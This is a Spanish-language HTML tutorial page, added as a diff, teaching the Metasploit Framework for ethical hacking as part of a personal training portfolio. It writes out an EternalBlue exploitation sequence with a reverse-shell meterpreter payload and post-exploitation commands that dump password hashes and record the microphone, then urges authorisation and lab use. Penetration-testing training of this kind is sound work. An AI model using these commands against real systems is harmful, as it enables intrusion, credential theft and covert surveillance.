@@ -1,0 +1,98 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Tema 10 - Metasploit Framework para Hacking Ético</title>
+  <style>
+    body { font-family: Arial, sans-serif; line-height: 1.6; padding: 20px; max-width: 1000px; margin: auto; background: #f8f9fa; color: #212529; }
+    h1, h2, h3 { color: #343a40; }
+    code, pre { background: #e9ecef; padding: 8px; border-radius: 5px; display: block; overflow-x: auto; }
+    ul { margin-bottom: 20px; }
+    a { color: #007bff; }
+  </style>
+</head>
+<body>
+  <h1>🛠️ Tema 10: Metasploit Framework</h1>
+  <p>Metasploit es una de las herramientas más potentes en ciberseguridad ofensiva. Permite la ejecución y desarrollo de exploits, pruebas de penetración y simulación de ataques reales. Es una herramienta imprescindible para todo hacker ético.</p>
+
+  <h2>🔍 ¿Qué es Metasploit?</h2>
+  <ul>
+    <li>Framework de explotación desarrollado originalmente por H.D. Moore.</li>
+    <li>Permite ejecutar exploits contra objetivos vulnerables.</li>
+    <li>Contiene miles de módulos: exploits, payloads, scanners, post-exploitation, etc.</li>
+    <li>Desarrollado en Ruby. Se puede extender con scripts personalizados.</li>
+  </ul>
+
+  <h2>🧰 Componentes de Metasploit</h2>
+  <ul>
+    <li><strong>Exploits:</strong> Código que aprovecha una vulnerabilidad.</li>
+    <li><strong>Payloads:</strong> Qué hacer tras la explotación (ej: abrir shell, meterpreter).</li>
+    <li><strong>Encoders:</strong> Ocultan el payload para evadir antivirus.</li>
+    <li><strong>Auxiliary:</strong> Escaneos, sniffers, fuzzers, etc.</li>
+    <li><strong>Post:</strong> Módulos post-explotación (elevación de privilegios, keyloggers).</li>
+  </ul>
+
+  <h2>🚀 Instalación</h2>
+  <p>En Kali Linux ya viene instalado por defecto. Para instalarlo manualmente:</p>
+  <pre><code>sudo apt update && sudo apt install metasploit-framework</code></pre>
+
+  <h2>🔄 Iniciar Metasploit</h2>
+  <pre><code>msfconsole</code></pre>
+
+  <h2>📚 Comandos básicos</h2>
+  <pre><code>search nombre_modulo        # Buscar módulos
+use ruta/del/modulo        # Usar módulo
+show options               # Ver opciones necesarias
+set RHOSTS 192.168.1.100   # Establecer objetivo
+set PAYLOAD windows/meterpreter/reverse_tcp
+exploit                    # Ejecutar ataque</code></pre>
+
+  <h2>🔎 Integración con Nmap</h2>
+  <p>Importa resultados de Nmap para detectar servicios y vulnerabilidades:</p>
+  <pre><code>db_nmap -sV -O 192.168.1.0/24</code></pre>
+  <p>Luego podrás hacer:</p>
+  <pre><code>hosts
+services
+vulns</code></pre>
+
+  <h2>🔥 Ejemplo de explotación: MS17-010 (EternalBlue)</h2>
+  <pre><code>use exploit/windows/smb/ms17_010_eternalblue
+set RHOSTS 192.168.1.105
+set PAYLOAD windows/x64/meterpreter/reverse_tcp
+set LHOST 192.168.1.10
+run</code></pre>
+
+  <h2>🐚 Meterpreter</h2>
+  <ul>
+    <li>Shell avanzada post-explotación.</li>
+    <li>Permite: capturar pantallas, webcams, hashdump, keylogger, pivoting, etc.</li>
+  </ul>
+  <pre><code>getuid          # Usuario actual
+sysinfo         # Información del sistema
+hashdump        # Obtener hashes de contraseñas
+record_mic      # Grabar audio del micrófono</code></pre>
+
+  <h2>🔒 Buenas prácticas en hacking ético</h2>
+  <ul>
+    <li>Documentar cada paso y resultado.</li>
+    <li>No atacar redes sin autorización explícita.</li>
+    <li>Emplear entornos de laboratorio (como bWAPP, DVWA, Metasploitable).</li>
+    <li>Analizar el impacto de cada explotación y su explotación responsable.</li>
+  </ul>
+
+  <h2>📘 Recursos adicionales</h2>
+  <ul>
+    <li><a href="https://docs.metasploit.com" target="_blank">Documentación oficial</a></li>
+    <li><a href="https://github.com/rapid7/metasploit-framework" target="_blank">Repositorio GitHub</a></li>
+    <li><a href="https://metasploit.help.rapid7.com/docs" target="_blank">Guías y tutoriales</a></li>
+  </ul>
+
+  <p>🔐 <em>Dominar Metasploit marca la diferencia entre un aficionado y un profesional del pentesting.</em></p>
+
+      <p> <strong>© 2025 [sualba.dev] Todos los derechos reservados
+
+Este material forma parte de mi portfolio profesional y ha sido desarrollado como parte de mi formación en ciberseguridad. </strong>
+
+</body>
+</html>
